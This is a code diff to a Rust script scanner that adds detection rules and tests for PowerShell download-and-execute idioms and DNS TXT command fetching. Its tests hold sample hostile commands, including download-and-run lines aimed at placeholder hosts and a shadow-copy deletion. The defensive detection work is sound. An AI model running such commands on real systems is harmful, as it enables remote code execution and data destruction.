@@ -24,6 +24,16 @@ const RULES: &[(&str, bool, &[&str])] = &[
     ("Downloads and runs code", false, &["| iex", "iwr "]),
     ("Downloads and runs code", false, &["| iex", "irm "]),
     ("Downloads and runs code", false, &["invoke-expression", "invoke-restmethod"]),
+    ("Downloads and runs code", false, &["iex ", "invoke-restmethod"]),
+    // [ScriptBlock]::Create(<downloaded text>): Invoke-Expression without the word
+    ("Downloads and runs code", true, &["downloadstring", "scriptblock]::create"]),
+    ("Downloads and runs code", false, &["invoke-webrequest", "scriptblock]::create"]),
+    ("Downloads and runs code", false, &["invoke-restmethod", "scriptblock]::create"]),
+    ("Downloads and runs code", false, &["iwr ", "scriptblock]::create"]),
+    ("Downloads and runs code", false, &["irm ", "scriptblock]::create"]),
+    // the command hides in a DNS TXT record (ClickFix variants): no web request to spot
+    ("Runs a command fetched from DNS", false, &["-type txt", "iex"]),
+    ("Runs a command fetched from DNS", false, &["nslookup", "=txt", "iex"]),
     ("Downloads and runs code", false, &["bitsadmin", "/transfer"]),
     ("Downloads and runs code", false, &["certutil", "-urlcache"]),
     ("Runs a remote script with mshta", true, &["mshta", "http"]),
@@ -402,6 +412,10 @@ mod tests {
     fn plain_rules() {
         assert_eq!(check(b"vssadmin.exe Delete Shadows /All /Quiet"), ["Script: Deletes shadow copies (ransomware)"]);
         assert_eq!(check(b"IEX (New-Object Net.WebClient).DownloadString('http://x/a')"), ["Script: Downloads and runs code"]);
+        assert_eq!(check(b"$c = Invoke-RestMethod -Uri $u\niex $c"), ["Suspicious script: Downloads and runs code"]);
+        assert_eq!(check(b"[ScriptBlock]::Create((New-Object Net.WebClient).DownloadString('http://x')).Invoke()"), ["Script: Downloads and runs code"]);
+        assert_eq!(check(b"$w = iwr 'http://x'; & ([scriptblock]::Create($w.Content))"), ["Suspicious script: Downloads and runs code"]);
+        assert_eq!(check(b"$x = (Resolve-DnsName -Type TXT a.example).Strings; iex $x"), ["Suspicious script: Runs a command fetched from DNS"]);
         assert!(check(b"Write-Host 'hello'; Get-ChildItem").is_empty());
         assert!(check(b"@echo off\r\ncopy a b\r\n").is_empty());
     }
